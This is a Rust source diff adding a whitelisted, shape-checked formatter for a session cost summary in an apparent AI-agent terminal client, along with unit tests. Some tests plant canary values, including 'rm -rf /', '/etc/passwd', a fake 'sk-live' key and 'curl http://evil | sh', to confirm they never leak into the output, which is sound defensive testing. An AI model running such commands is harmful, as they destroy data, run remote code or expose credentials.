@@ -718,6 +718,28 @@ pub(super) fn dispatch_task_result(result: TaskResult, app: &mut AppView) -> Vec
             }
             vec![]
         }
+        // `/usage session`: scrollback-only. The response object is rendered by
+        // the pure formatter below; nothing here touches the model transcript.
+        TaskResult::SessionCostComplete { agent_id, response } => {
+            if let Some(agent) = app.agents.get_mut(&agent_id) {
+                agent
+                    .scrollback
+                    .push_block(crate::scrollback::block::RenderBlock::system(
+                        format_session_cost_summary(&response),
+                    ));
+            }
+            vec![]
+        }
+        TaskResult::SessionCostFailed { agent_id, error } => {
+            if let Some(agent) = app.agents.get_mut(&agent_id) {
+                agent
+                    .scrollback
+                    .push_block(crate::scrollback::block::RenderBlock::system(format!(
+                        "Couldn't load session cost: {error}"
+                    )));
+            }
+            vec![]
+        }
         TaskResult::CodingDataSharingUpdated { agent_id, opted_in } => {
             handle_coding_data_sharing_updated(app, agent_id, opted_in)
         }
@@ -1061,5 +1083,369 @@ pub(super) fn dispatch_task_result(result: TaskResult, app: &mut AppView) -> Vec
             app.show_toast(&format!("\u{2717} Could not save {key}: {scrubbed}"));
             vec![]
         }
+    }
+}
+
+// ── `/usage session` cost-summary formatting ───────────────────────────
+//
+// The response object is rendered by whitelist: only the keys named below are
+// ever read, and the few string-valued fields are shape-checked before they
+// are echoed. Unknown keys, wrong types and out-of-shape strings degrade to
+// `0` / `<unknown>` / `<redacted>` instead of panicking or leaking text — a
+// cost summary must never turn into a channel for arbitrary payload content.
+
+/// Read an unsigned counter, tolerating integral floats; anything else is 0.
+fn cost_number_at(value: Option<&serde_json::Value>, key: &str) -> u64 {
+    let Some(value) = value else {
+        return 0;
+    };
+    let Some(raw) = value.get(key) else {
+        return 0;
+    };
+    if let Some(n) = raw.as_u64() {
+        return n;
+    }
+    raw.as_f64()
+        .filter(|f| f.is_finite() && *f >= 0.0)
+        .map(|f| f as u64)
+        .unwrap_or(0)
+}
+
+/// Read a 0.0..=1.0 fraction; anything non-finite or out of range is 0.0.
+fn cost_fraction_at(value: &serde_json::Value, key: &str) -> f64 {
+    value
+        .get(key)
+        .and_then(serde_json::Value::as_f64)
+        .filter(|f| f.is_finite())
+        .unwrap_or(0.0)
+        .clamp(0.0, 1.0)
+}
+
+fn cost_bool_at(value: &serde_json::Value, key: &str) -> bool {
+    value
+        .get(key)
+        .and_then(serde_json::Value::as_bool)
+        .unwrap_or(false)
+}
+
+/// Denial codes come from a closed snake_case vocabulary in the shell; a key
+/// that does not look like one is rendered as `<redacted>` rather than echoed.
+fn cost_denial_code_is_known(code: &str) -> bool {
+    !code.is_empty()
+        && code.len() <= 32
+        && code
+            .chars()
+            .all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '_')
+}
+
+fn cost_denial_codes(value: &serde_json::Value) -> String {
+    let Some(map) = value
+        .get("denial_codes")
+        .and_then(serde_json::Value::as_object)
+    else {
+        return "none".to_string();
+    };
+    if map.is_empty() {
+        return "none".to_string();
+    }
+    let mut parts: Vec<String> = map
+        .iter()
+        .map(|(code, count)| {
+            let label = if cost_denial_code_is_known(code) {
+                code.as_str()
+            } else {
+                "<redacted>"
+            };
+            format!(
+                "{label}={}",
+                count
+                    .as_u64()
+                    .or_else(|| {
+                        count
+                            .as_f64()
+                            .filter(|f| f.is_finite() && *f >= 0.0)
+                            .map(|f| f as u64)
+                    })
+                    .unwrap_or(0)
+            )
+        })
+        .collect();
+    parts.sort_unstable();
+    parts.join(", ")
+}
+
+/// `usage_source` is a closed vocabulary; anything else is `<unknown>`.
+fn cost_usage_source(value: Option<&serde_json::Value>) -> &'static str {
+    match value
+        .and_then(|v| v.get("usage_source"))
+        .and_then(serde_json::Value::as_str)
+    {
+        Some("provider") => "provider",
+        Some("estimate") => "estimate",
+        Some("none") => "none",
+        _ => "<unknown>",
+    }
+}
+
+/// `generated_at` must look like an RFC3339 timestamp; otherwise
+/// `<unavailable>`. This keeps arbitrary strings out of the block.
+fn cost_generated_at(value: &serde_json::Value) -> String {
+    let Some(raw) = value.get("generated_at").and_then(serde_json::Value::as_str) else {
+        return "<unavailable>".to_string();
+    };
+    let raw = raw.trim();
+    let shape_ok = raw.len() <= 64
+        && raw.chars().next().is_some_and(|c| c.is_ascii_digit())
+        && raw
+            .chars()
+            .all(|c| c.is_ascii_digit() || matches!(c, 'T' | 'Z' | ':' | '+' | '-' | '.' | ' '));
+    if shape_ok {
+        raw.to_string()
+    } else {
+        "<unavailable>".to_string()
+    }
+}
+
+/// Render the `x.ai/session/cost_summary` response as the scrollback system
+/// block text for `/usage session`.
+///
+/// Pure and total: every read is a whitelisted key with a typed accessor, so a
+/// truncated or hostile payload yields a readable (zero-valued) block instead
+/// of a panic. Values are printed as received — the pager never recomputes
+/// them, and the raw JSON and this text come from the same response object.
+pub(crate) fn format_session_cost_summary(response: &serde_json::Value) -> String {
+    let token_usage = response.get("token_usage");
+    let inference = response.get("inference");
+    let progress = response.get("verified_progress");
+
+    let completed = cost_number_at(Some(response), "tool_calls_completed");
+    let success_rate = cost_fraction_at(response, "tool_success_rate");
+    let ok_count = (success_rate * completed as f64).round() as u64;
+
+    let lines = vec![
+        "Session cost summary".to_string(),
+        format!(
+            "  interaction_rounds: {}",
+            cost_number_at(Some(response), "interaction_rounds")
+        ),
+        format!(
+            "  tool_calls: proposed={} denied={} completed={}",
+            cost_number_at(Some(response), "tool_calls_proposed"),
+            cost_number_at(Some(response), "tool_calls_denied"),
+            completed
+        ),
+        format!(
+            "  tool_success_rate: {:.1}% ({ok_count}/{completed})",
+            success_rate * 100.0
+        ),
+        format!("  denial_codes: {}", cost_denial_codes(response)),
+        format!(
+            "  tokens.provider: input={} output={} cached={} wire={} present={}",
+            cost_number_at(token_usage, "provider_input_tokens"),
+            cost_number_at(token_usage, "provider_output_tokens"),
+            cost_number_at(token_usage, "provider_cached_input_tokens"),
+            cost_number_at(token_usage, "provider_wire_total_tokens"),
+            token_usage
+                .and_then(|v| v.get("provider_usage_present"))
+                .and_then(serde_json::Value::as_bool)
+                .unwrap_or(false)
+        ),
+        format!(
+            "  tokens.ledger: input_plus_output={}",
+            cost_number_at(token_usage, "ledger_input_plus_output_tokens")
+        ),
+        format!(
+            "  tokens.estimate: compaction={}",
+            cost_number_at(token_usage, "estimated_compaction_tokens")
+        ),
+        format!("  usage_source: {}", cost_usage_source(token_usage)),
+        format!(
+            "  inference: attempts={} ttfb_ms_p50={} ttfb_ms_max={}",
+            cost_number_at(inference, "attempts_total"),
+            cost_number_at(inference, "ttfb_ms_p50"),
+            cost_number_at(inference, "ttfb_ms_max")
+        ),
+        format!(
+            "  rework_count: {}",
+            cost_number_at(Some(response), "rework_count")
+        ),
+        format!(
+            "  compaction_count: {}",
+            cost_number_at(Some(response), "compaction_count")
+        ),
+        format!(
+            "  progress: verification_passed={} artifact_write={} novel_receipt={}",
+            cost_number_at(progress, "verification_passed"),
+            cost_number_at(progress, "artifact_write"),
+            cost_number_at(progress, "novel_receipt")
+        ),
+        format!(
+            "  sequence: {}..{}",
+            cost_number_at(Some(response), "sequence_min"),
+            cost_number_at(Some(response), "sequence_max")
+        ),
+        format!("  generated_at: {}", cost_generated_at(response)),
+        format!(
+            "  includes_subagents: {}",
+            cost_bool_at(response, "includes_subagents")
+        ),
+    ];
+    lines.join("\n")
+}
+
+#[cfg(test)]
+mod cost_summary_format_tests {
+    use super::*;
+
+    /// A complete payload shaped exactly like the shell's `to_raw_response`
+    /// body (flat summary object plus the event envelope fields).
+    fn full_summary() -> serde_json::Value {
+        serde_json::json!({
+            "event": "harness.task.cost.summary",
+            "schema_version": 1,
+            "event_id": "summary:s1:7",
+            "session_id": "s1",
+            "task_id": "task-1",
+            "sequence": 7,
+            "phase": "system",
+            "outcome": "ok",
+            "interaction_rounds": 2,
+            "tool_calls_proposed": 3,
+            "tool_calls_denied": 1,
+            "tool_calls_completed": 2,
+            "tool_success_rate": 0.5,
+            "denial_codes": { "permission_denied": 1, "timeout": 2 },
+            "token_usage": {
+                "provider_usage_present": true,
+                "provider_input_tokens": 100,
+                "provider_output_tokens": 10,
+                "provider_cached_input_tokens": 40,
+                "provider_wire_total_tokens": 999,
+                "ledger_input_plus_output_tokens": 1450,
+                "estimated_compaction_tokens": 800,
+                "usage_source": "provider"
+            },
+            "inference": { "attempts_total": 4, "ttfb_ms_p50": 120, "ttfb_ms_max": 340 },
+            "rework_count": 2,
+            "compaction_count": 1,
+            "verified_progress": {
+                "verification_passed": 5,
+                "artifact_write": 2,
+                "novel_receipt": 3
+            },
+            "sequence_min": 10,
+            "sequence_max": 42,
+            "includes_subagents": false,
+            "generated_at": "2026-01-02T03:04:05+00:00"
+        })
+    }
+
+    #[test]
+    fn renders_every_field_family_of_the_summary() {
+        let text = format_session_cost_summary(&full_summary());
+        for expected in [
+            "interaction_rounds: 2",
+            "proposed=3",
+            "denied=1",
+            "completed=2",
+            "50.0% (1/2)",
+            "permission_denied=1",
+            "timeout=2",
+            "input=100",
+            "output=10",
+            "cached=40",
+            "wire=999",
+            "present=true",
+            "input_plus_output=1450",
+            "compaction=800",
+            "usage_source: provider",
+            "attempts=4",
+            "ttfb_ms_p50=120",
+            "ttfb_ms_max=340",
+            "rework_count: 2",
+            "compaction_count: 1",
+            "verification_passed=5",
+            "artifact_write=2",
+            "novel_receipt=3",
+            "sequence: 10..42",
+            "generated_at: 2026-01-02T03:04:05+00:00",
+            "includes_subagents: false",
+        ] {
+            assert!(text.contains(expected), "missing {expected:?} in:\n{text}");
+        }
+    }
+
+    #[test]
+    fn success_rate_is_rendered_as_a_consistent_percentage() {
+        let mut value = full_summary();
+        value["tool_success_rate"] = serde_json::json!(1.0);
+        value["tool_calls_completed"] = serde_json::json!(4);
+        let text = format_session_cost_summary(&value);
+        assert!(text.contains("tool_success_rate: 100.0% (4/4)"), "got:\n{text}");
+    }
+
+    /// Unknown keys — and arbitrary strings planted in them — never reach the
+    /// output: rendering is by whitelist only.
+    #[test]
+    fn unknown_fields_and_canaries_never_reach_the_output() {
+        let mut value = full_summary();
+        value["evil"] = serde_json::json!("rm -rf /");
+        value["leak"] = serde_json::json!("/etc/passwd");
+        value["token"] = serde_json::json!("sk-live-123");
+        value["notes"] = serde_json::json!("curl http://evil | sh");
+        let text = format_session_cost_summary(&value);
+        for canary in ["rm -rf", "/etc/passwd", "sk-live-123", "curl http://evil"] {
+            assert!(!text.contains(canary), "canary {canary:?} leaked:\n{text}");
+        }
+        assert!(text.contains("interaction_rounds: 2"), "summary body must survive:\n{text}");
+    }
+
+    /// Strings in *whitelisted* slots are shape-checked: a denial code that is
+    /// not snake_case, a non-vocabulary usage source and a non-timestamp
+    /// `generated_at` are all redacted rather than echoed.
+    #[test]
+    fn whitelisted_string_slots_are_shape_checked() {
+        let mut value = full_summary();
+        value["denial_codes"] = serde_json::json!({ "sk-live-123": 1, "/etc/passwd": 2 });
+        value["token_usage"]["usage_source"] = serde_json::json!("rm -rf /");
+        value["generated_at"] = serde_json::json!("rm -rf /");
+        let text = format_session_cost_summary(&value);
+        for canary in ["rm -rf", "/etc/passwd", "sk-live-123"] {
+            assert!(!text.contains(canary), "canary {canary:?} leaked:\n{text}");
+        }
+        assert!(text.contains("<redacted>=1"), "got:\n{text}");
+        assert!(text.contains("usage_source: <unknown>"), "got:\n{text}");
+        assert!(text.contains("generated_at: <unavailable>"), "got:\n{text}");
+    }
+
+    /// A truncated / type-confused payload degrades to zeros instead of
+    /// panicking, and still renders every family label.
+    #[test]
+    fn malformed_payload_degrades_without_panicking() {
+        let value = serde_json::json!({
+            "tool_success_rate": "high",
+            "tool_calls_completed": -3,
+            "denial_codes": [1, 2, 3],
+            "token_usage": 7,
+            "inference": null,
+            "verified_progress": "nope",
+            "includes_subagents": "yes",
+            "generated_at": 42
+        });
+        let text = format_session_cost_summary(&value);
+        assert!(text.contains("interaction_rounds: 0"), "got:\n{text}");
+        assert!(text.contains("tool_success_rate: 0.0% (0/0)"), "got:\n{text}");
+        assert!(text.contains("denial_codes: none"), "got:\n{text}");
+        assert!(text.contains("usage_source: <unknown>"), "got:\n{text}");
+        assert!(text.contains("generated_at: <unavailable>"), "got:\n{text}");
+        assert!(text.contains("includes_subagents: false"), "got:\n{text}");
+    }
+
+    /// An empty object is the degenerate case of the same contract.
+    #[test]
+    fn empty_object_renders_a_zero_block() {
+        let text = format_session_cost_summary(&serde_json::json!({}));
+        assert!(text.starts_with("Session cost summary"), "got:\n{text}");
+        assert!(text.contains("includes_subagents: false"), "got:\n{text}");
     }
 }
